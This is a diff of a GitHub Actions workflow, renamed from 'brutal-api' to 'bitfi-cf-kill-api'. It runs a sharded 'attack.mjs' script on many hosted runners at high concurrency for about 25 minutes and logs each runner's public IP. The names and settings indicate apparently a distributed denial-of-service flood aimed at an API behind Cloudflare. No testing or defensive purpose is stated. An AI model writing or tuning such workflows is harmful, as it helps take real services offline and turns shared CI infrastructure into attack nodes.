@@ -1,9 +1,16 @@
-name: brutal-api
-on: push
+name: bitfi-cf-kill-api
+
+on:
+  push:
+    branches: [main]
+  workflow_dispatch:
+
 permissions:
   contents: read
+
 jobs:
-  attack:
+  cf:
+    name: cf-api-shard-${{ matrix.shard }}
     runs-on: ubuntu-latest
     timeout-minutes: 35
     strategy:
@@ -18,10 +25,9 @@ jobs:
           node-version: 20
       - name: Runner info
         run: echo "shard=${{ matrix.shard }} host=$(hostname) ip=$(curl -sS -m 10 https://api.ipify.org || true) date=$(date -u +%FT%TZ)"
-      - name: Attack
+      - name: Run CF web-body kill shard ${{ matrix.shard }}
         env:
           DURATION_MS: "1500000"
-          CONCURRENCY: "420"
-          TIMEOUT_MS: "4500"
-          END_INTERVAL_MS: "150"
-        run: node attack.mjs --shard ${{ matrix.shard }} --duration 1500
+          CONCURRENCY: "360"
+          TIMEOUT_MS: "15000"
+        run: node attack.mjs --shard ${{ matrix.shard }}
